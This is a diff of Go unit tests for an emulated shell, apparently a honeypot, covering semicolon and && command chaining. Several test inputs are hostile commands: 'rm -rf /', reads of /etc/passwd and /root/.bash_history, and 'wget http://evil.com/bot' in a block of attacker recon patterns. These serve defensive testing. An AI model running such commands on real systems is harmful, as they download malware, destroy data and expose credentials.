@@ -458,14 +458,17 @@ func TestPipeReadOnlyStillProtected(t *testing.T) {
 	}
 }
 
-func TestPipeCommandInjectionViaPipeOperator(t *testing.T) {
+func TestPipeWithSemicolonChaining(t *testing.T) {
 	s := newState()
-	// Semicolons inside pipe stages should not be interpreted.
+	// Semicolons split before pipes: "echo hello | cat" then "rm -rf /".
 	out := Execute("echo hello | cat; rm -rf /", s)
-	// The semicolon is part of the "cat;" command name, which doesn't exist.
-	// The whole thing is one pipeline stage after "echo hello".
-	if strings.Contains(out, "Read-only") {
-		t.Error("semicolon in pipe stage was interpreted")
+	// echo hello | cat should produce "hello".
+	if !strings.Contains(out, "hello") {
+		t.Errorf("pipe+semicolon: missing hello: %q", out)
+	}
+	// rm -rf / should hit the read-only guard.
+	if !strings.Contains(out, "Read-only") {
+		t.Errorf("pipe+semicolon: rm should be blocked: %q", out)
 	}
 }
 
@@ -722,5 +725,177 @@ func TestAwkNoCodeExecution(t *testing.T) {
 				t.Errorf("awk executed real code: cmd=%q out=%q", cmd, out)
 			}
 		}()
+	}
+}
+
+// ==========================================================================
+// Semicolon and && command chaining tests
+// ==========================================================================
+
+func TestSemicolonBasic(t *testing.T) {
+	s := newState()
+	out := Execute("whoami; hostname", s)
+	if !strings.Contains(out, "root") {
+		t.Errorf("semicolon: missing whoami output: %q", out)
+	}
+	if !strings.Contains(out, "mx1") {
+		t.Errorf("semicolon: missing hostname output: %q", out)
+	}
+}
+
+func TestSemicolonThreeCommands(t *testing.T) {
+	s := newState()
+	out := Execute("whoami; id; hostname", s)
+	if !strings.Contains(out, "root") {
+		t.Errorf("three cmds: missing root: %q", out)
+	}
+	if !strings.Contains(out, "uid=0") {
+		t.Errorf("three cmds: missing uid: %q", out)
+	}
+	if !strings.Contains(out, "mx1") {
+		t.Errorf("three cmds: missing hostname: %q", out)
+	}
+}
+
+func TestAndChainBasic(t *testing.T) {
+	s := newState()
+	out := Execute("whoami && hostname", s)
+	if !strings.Contains(out, "root") {
+		t.Errorf("&&: missing whoami: %q", out)
+	}
+	if !strings.Contains(out, "mx1") {
+		t.Errorf("&&: missing hostname: %q", out)
+	}
+}
+
+func TestSemicolonWithPipe(t *testing.T) {
+	s := newState()
+	// First command is a pipeline, second is standalone.
+	out := Execute("cat /etc/passwd | grep root; hostname", s)
+	if !strings.Contains(out, "root:x:0:0") {
+		t.Errorf("semicolon+pipe: missing grep result: %q", out)
+	}
+	if !strings.Contains(out, "mx1") {
+		t.Errorf("semicolon+pipe: missing hostname: %q", out)
+	}
+}
+
+func TestAndChainWithPipe(t *testing.T) {
+	s := newState()
+	out := Execute("ps aux | grep sshd && whoami", s)
+	if !strings.Contains(out, "sshd") {
+		t.Errorf("&&+pipe: missing sshd: %q", out)
+	}
+	if !strings.Contains(out, "root") {
+		t.Errorf("&&+pipe: missing whoami: %q", out)
+	}
+}
+
+func TestSemicolonEmptySegments(t *testing.T) {
+	s := newState()
+	// Leading/trailing/double semicolons should not cause issues.
+	out := Execute("; whoami ;; hostname ;", s)
+	if !strings.Contains(out, "root") {
+		t.Errorf("empty segments: missing root: %q", out)
+	}
+}
+
+func TestSemicolonCdPersists(t *testing.T) {
+	s := newState()
+	// cd in the first segment should affect subsequent segments.
+	Execute("cd /etc; pwd", s)
+	if s.CWD != "/etc" {
+		t.Errorf("cd via semicolon did not persist: CWD=%q", s.CWD)
+	}
+}
+
+func TestSemicolonQuotedNotSplit(t *testing.T) {
+	s := newState()
+	// Semicolons inside quotes should NOT be split.
+	out := Execute("echo 'hello; world'", s)
+	if !strings.Contains(out, "hello; world") {
+		t.Errorf("quoted semicolon was split: %q", out)
+	}
+}
+
+func TestAndChainQuotedNotSplit(t *testing.T) {
+	s := newState()
+	out := Execute("echo 'a && b'", s)
+	if !strings.Contains(out, "a && b") {
+		t.Errorf("quoted && was split: %q", out)
+	}
+}
+
+func TestSemicolonDoesNotLeakState(t *testing.T) {
+	s := newState()
+	Execute("echo secret; echo other", s)
+	// StdinPipe and InPipeline should be cleared.
+	if s.StdinPipe != "" {
+		t.Errorf("StdinPipe leaked: %q", s.StdinPipe)
+	}
+	if s.InPipeline {
+		t.Error("InPipeline leaked")
+	}
+}
+
+func TestRealisticAttackerChaining(t *testing.T) {
+	s := newState()
+	// Common attacker recon pattern.
+	cmds := []string{
+		"uname -a; id; whoami",
+		"cat /etc/passwd; cat /etc/hosts",
+		"cd /tmp && wget http://evil.com/bot",
+		"ls -la /root && cat /root/.bash_history",
+		"ps aux | grep -v grep | wc -l; uptime",
+	}
+	for _, cmd := range cmds {
+		func() {
+			defer func() {
+				if r := recover(); r != nil {
+					t.Errorf("panic on %q: %v", cmd, r)
+				}
+			}()
+			out := Execute(cmd, s)
+			_ = out
+		}()
+	}
+}
+
+// splitCommandChain unit tests.
+
+func TestSplitCommandChainSimple(t *testing.T) {
+	segs := splitCommandChain("a; b; c")
+	if len(segs) != 3 {
+		t.Errorf("split ';' = %d segments, want 3: %v", len(segs), segs)
+	}
+}
+
+func TestSplitCommandChainAnd(t *testing.T) {
+	segs := splitCommandChain("a && b && c")
+	if len(segs) != 3 {
+		t.Errorf("split '&&' = %d segments, want 3: %v", len(segs), segs)
+	}
+}
+
+func TestSplitCommandChainSingleAmpersand(t *testing.T) {
+	segs := splitCommandChain("echo hello &")
+	// Single & should NOT split — it's kept as literal.
+	if len(segs) != 1 {
+		t.Errorf("single & split into %d segments, want 1: %v", len(segs), segs)
+	}
+}
+
+func TestSplitCommandChainDoubleSemicolon(t *testing.T) {
+	segs := splitCommandChain("case x in ;; esac")
+	// ;; should NOT split.
+	if len(segs) != 1 {
+		t.Errorf(";; split into %d segments, want 1: %v", len(segs), segs)
+	}
+}
+
+func TestSplitCommandChainMixed(t *testing.T) {
+	segs := splitCommandChain("a; b && c")
+	if len(segs) != 3 {
+		t.Errorf("mixed = %d segments, want 3: %v", len(segs), segs)
 	}
 }
